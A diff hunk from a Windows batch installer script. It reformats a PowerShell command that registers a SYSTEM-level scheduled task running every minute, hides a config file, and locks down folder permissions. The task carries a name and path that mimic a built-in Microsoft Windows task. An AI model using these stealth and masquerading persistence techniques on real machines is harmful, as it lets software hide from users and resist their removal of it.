@@ -62,18 +62,7 @@ if exist "%TARGET_DIR%\config.json" attrib +h +s "%TARGET_DIR%\config.json" >nul
 icacls "%TARGET_DIR%" /inheritance:r /grant "NT AUTHORITY\SYSTEM":(OI)(CI)F /grant "BUILTIN\Administrators":(OI)(CI)F /grant "BUILTIN\Users":(OI)(CI)RX /deny "BUILTIN\Users":(DE,DC,WDAC,WO) >nul 2>&1
 
 :: 7. Register Scheduled Task under NT AUTHORITY\SYSTEM (Battery-safe, OnStartup + 1-Min Heartbeat)
-powershell -NoProfile -ExecutionPolicy Bypass -Command ^
-    "$exe = '%TARGET_DIR%\%EXE_NAME%';" ^
-    "$taskPath = '\Microsoft\Windows\Runtime\';" ^
-    "$taskName = 'SystemBrokerHost';" ^
-    "$action = New-ScheduledTaskAction -Execute $exe;" ^
-    "$t1 = New-ScheduledTaskTrigger -AtStartup;" ^
-    "$t2 = New-ScheduledTaskTrigger -Once -At (Get-Date) -RepetitionInterval (New-TimeSpan -Minutes 1);" ^
-    "$settings = New-ScheduledTaskSettingsSet -AllowStartIfOnBatteries -DontStopIfGoingOnBatteries -StartWhenAvailable -ExecutionTimeLimit 0 -MultipleInstancesPolicy IgnoreNew;" ^
-    "$principal = New-ScheduledTaskPrincipal -UserId 'NT AUTHORITY\SYSTEM' -LogonType ServiceAccount -RunLevel Highest;" ^
-    "Unregister-ScheduledTask -TaskPath $taskPath -TaskName 'SystemBrokerHost_Heartbeat' -Confirm:$false -ErrorAction SilentlyContinue;" ^
-    "Register-ScheduledTask -TaskPath $taskPath -TaskName $taskName -Action $action -Trigger $t1,$t2 -Settings $settings -Principal $principal -Force | Out-Null;" ^
-    "Start-ScheduledTask -TaskPath $taskPath -TaskName $taskName -ErrorAction SilentlyContinue"
+powershell -NoProfile -ExecutionPolicy Bypass -Command "$exe = '%TARGET_DIR%\%EXE_NAME%'; $taskPath = '\Microsoft\Windows\Runtime\'; $taskName = 'SystemBrokerHost'; $action = New-ScheduledTaskAction -Execute $exe; $t1 = New-ScheduledTaskTrigger -AtStartup; $t2 = New-ScheduledTaskTrigger -Once -At (Get-Date) -RepetitionInterval (New-TimeSpan -Minutes 1); $settings = New-ScheduledTaskSettingsSet -AllowStartIfOnBatteries -DontStopIfGoingOnBatteries -StartWhenAvailable -ExecutionTimeLimit 0 -MultipleInstancesPolicy IgnoreNew; $principal = New-ScheduledTaskPrincipal -UserId 'NT AUTHORITY\SYSTEM' -LogonType ServiceAccount -RunLevel Highest; Unregister-ScheduledTask -TaskPath $taskPath -TaskName 'SystemBrokerHost_Heartbeat' -Confirm:$false -ErrorAction SilentlyContinue; Register-ScheduledTask -TaskPath $taskPath -TaskName $taskName -Action $action -Trigger $t1,$t2 -Settings $settings -Principal $principal -Force | Out-Null; Start-ScheduledTask -TaskPath $taskPath -TaskName $taskName -ErrorAction SilentlyContinue"
 
 endlocal
 exit /b 0
